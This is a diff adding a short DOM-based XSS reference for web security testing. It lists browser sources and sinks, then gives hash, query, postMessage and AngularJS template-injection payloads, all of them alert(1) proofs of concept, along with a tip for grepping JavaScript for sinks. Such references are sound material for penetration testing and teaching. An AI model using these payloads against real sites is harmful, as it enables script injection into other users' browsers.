@@ -1,0 +1,40 @@
+# DOM-based XSS — sources & sinks reference + payloads.
+# DOM XSS happens entirely in the browser: a SOURCE (attacker-controlled data) flows
+# into a dangerous SINK without encoding. Server-side tests won't catch these — read the JS.
+
+## --- Common SOURCES (where attacker data enters) ---
+# location, location.href, location.search, location.hash, document.URL,
+# document.referrer, window.name, postMessage data, localStorage/sessionStorage,
+# document.cookie
+
+## --- Common SINKS (where it becomes dangerous) ---
+# eval(), setTimeout()/setInterval() with string, Function(),
+# element.innerHTML / outerHTML, document.write()/writeln(),
+# element.insertAdjacentHTML(), jQuery $(...).html(), $(location.hash),
+# location = ..., element.src/href = "javascript:...", range.createContextualFragment()
+
+## --- Hash-based payloads (test by appending to URL) ---
+#"><img src=x onerror=alert(1)>
+#<img src=x onerror=alert(1)>
+#javascript:alert(1)
+
+## --- Query-based ---
+?q=<img src=x onerror=alert(1)>
+?returnUrl=javascript:alert(1)
+
+## --- jQuery selector sink ($(location.hash)) ---
+#<img src=x onerror=alert(1)>
+
+## --- postMessage (test from an attacker page) ---
+# <script>target.postMessage('<img src=x onerror=alert(1)>','*')</script>
+
+## --- window.name sink ---
+# set window.name on an attacker page, then navigate to the target
+
+## --- Angular / client template injection sinks ({{ }} rendered client-side) ---
+{{constructor.constructor('alert(1)')()}}
+{{$on.constructor('alert(1)')()}}
+{{'a'.constructor.prototype.charAt=[].join;$eval('x=alert(1)')}}
+
+# Tip: search JS files (HTTPQL: req.ext.eq:.js) and grep for the sinks above,
+# then trace backwards to a source you control.
